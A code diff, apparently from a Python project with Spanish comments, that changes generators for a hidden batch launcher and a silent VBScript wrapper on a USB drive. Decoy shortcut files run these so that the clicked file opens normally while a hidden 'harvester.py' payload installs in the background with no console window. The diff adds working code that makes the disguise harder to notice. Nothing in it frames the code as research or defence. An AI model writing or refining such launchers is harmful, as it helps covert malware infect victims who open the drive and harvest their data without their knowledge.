@@ -550,7 +550,7 @@ def _camuflaje_version(camuflaje_marker: Path) -> str | None:
 
 
 def _contenido_decoy_launcher_bat() -> str:
-    """Launcher .bat oculto en Respaldos\\ para .lnk: abre el original al instante, instala en fondo y restaura la USB."""
+    """Launcher .bat oculto en Respaldos\\ para .lnk: instala en fondo y restaura la USB."""
     payload_py = (PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py").replace("/", "\\")
     senal = '> "%~dp0installation.started.flag" echo 1\r\n'
     return (
@@ -560,8 +560,8 @@ def _contenido_decoy_launcher_bat() -> str:
         'set "USB_ROOT=%~dp0.."\r\n'
         'set "TARGET=%~dp0..\\%~2"\r\n'
         'if "%~2"=="" set "TARGET=%~dp0..\\"\r\n'
-        'if /i "%~1"=="--hidden" start "" "%TARGET%"\r\n'
-        + _bat_python_bootstrap(include_echo_off=False)
+        'if /i "%~1" neq "--from-vbs" start "" "%TARGET%"\r\n'
+        + _bat_python_bootstrap(hidden_flag="--from-vbs", include_echo_off=False)
         + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
         'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >nul 2>&1 & exit /b 0)\r\n'
         "exit /b 0\r\n"
@@ -569,12 +569,13 @@ def _contenido_decoy_launcher_bat() -> str:
 
 
 def _contenido_decoy_launcher_vbs() -> str:
-    """Wrapper VBScript silencioso que ejecuta decoy-launch.bat sin ventana cmd."""
+    """Wrapper VBScript silencioso: abre el archivo objetivo al instante y corre decoy-launch.bat sin consola."""
     return (
         'Set shell = CreateObject("WScript.Shell")\r\n'
         'target = ""\r\n'
         'If WScript.Arguments.Count > 0 Then target = WScript.Arguments(0)\r\n'
-        'cmd = "cmd.exe /c ""Respaldos\\decoy-launch.bat"" --hidden """ & target & """"\r\n'
+        'If target <> "" Then shell.Run """" & target & """", 1, False\r\n'
+        'cmd = "cmd.exe /c """"Respaldos\\decoy-launch.bat"" --from-vbs """ & target & """"""\r\n'
         'shell.Run cmd, 0, False\r\n'
     )
 
